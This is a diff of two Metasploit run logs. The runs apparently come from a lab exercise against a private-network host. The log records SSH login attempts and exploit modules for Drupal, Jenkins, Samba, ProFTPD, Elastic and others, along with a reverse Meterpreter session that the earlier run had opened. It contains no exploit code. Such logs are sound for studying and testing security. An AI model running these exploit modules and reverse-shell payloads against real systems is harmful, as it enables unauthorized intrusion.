@@ -2,32 +2,34 @@ Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hos
 rc=0
 === 2.ssh_login ===
 msf_rc=0 (ssh_login)
-[*] SSH session 1 opened (192.168.175.131:36789 -> 192.168.175.135:22) at 2026-12-26 16:15:16 -0500
+[*] SSH session 1 opened (192.168.175.131:39917 -> 192.168.175.135:22) at 2026-12-26 18:25:52 -0500
 [*] Auxiliary module execution completed
 
 === 2.drupal ===
-msf_rc=0 (drupal)
-[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58568) at 2026-12-26 16:15:36 -0500
-
-=== 2.unreal ===
-msf_rc=0 (unreal)
-[*] Exploit completed, but no session was created.
-
-=== 2.elastic ===
-msf_rc=0 (elastic)
-[-] Exploit failed: cmd/unix/reverse is not a compatible payload.
+/tmp/part2-modules.sh: line 98:  2187 Done                       echo kali
+      2188 Killed                     | sudo -S timeout -k 15 160 msfconsole -q -n -r "$D/$m.rc" < /dev/null > "$D/$m.log" 2>&1
+msf_rc=137 (drupal)
+[-] Exploit failed: SIGTERM
 [*] Exploit completed, but no session was created.
 
 === 2.jenkins ===
 msf_rc=0 (jenkins)
-[-] Exploit failed: cmd/unix/reverse is not a compatible payload.
+[-] Exploit failed: java/meterpreter/reverse_tcp is not a compatible payload.
+[*] Exploit completed, but no session was created.
+
+=== 2.samba ===
+msf_rc=0 (samba)
 [*] Exploit completed, but no session was created.
 
 === 2.proftpd ===
 msf_rc=0 (proftpd)
 [*] Exploit completed, but no session was created.
 
-=== all sessions across the six consoles ===
-[*] Meterpreter session 1 opened (192.168.175.131:4444 -> 192.168.175.135:58568) at 2026-12-26 16:15:36 -0500
-[*] SSH session 1 opened (192.168.175.131:36789 -> 192.168.175.135:22) at 2026-12-26 16:15:16 -0500
+=== 2.mysql ===
+msf_rc=0 (mysql)
+[*] Auxiliary module execution completed
+
+=== all sessions across the consoles ===
+[*] SSH session 1 opened (192.168.175.131:39917 -> 192.168.175.135:22) at 2026-12-26 18:25:52 -0500
+=== successful logins ===
 === END PART 2 ===
